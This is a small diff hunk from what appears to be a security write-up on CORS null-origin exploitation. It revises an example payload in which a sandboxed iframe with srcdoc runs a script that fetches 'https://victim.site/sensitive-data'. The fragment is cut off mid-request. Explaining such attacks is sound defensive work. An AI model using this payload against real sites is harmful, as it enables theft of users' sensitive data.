@@ -147,7 +147,7 @@ Content-Type: application/xml
 In an exploit scenario, an attacker embeds a sandboxed `iframe` on their malicious site. The `sandbox` attribute forces the browser to set the `Origin` of requests initiated from within that frame to `null`.
 
 ```html
-<iframe sandbox="allow-scripts allow-top-navigation allow-forms" src="data:text/html,
+<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="
     <script>
         fetch('https://victim.site/sensitive-data', {
             method: 'GET',
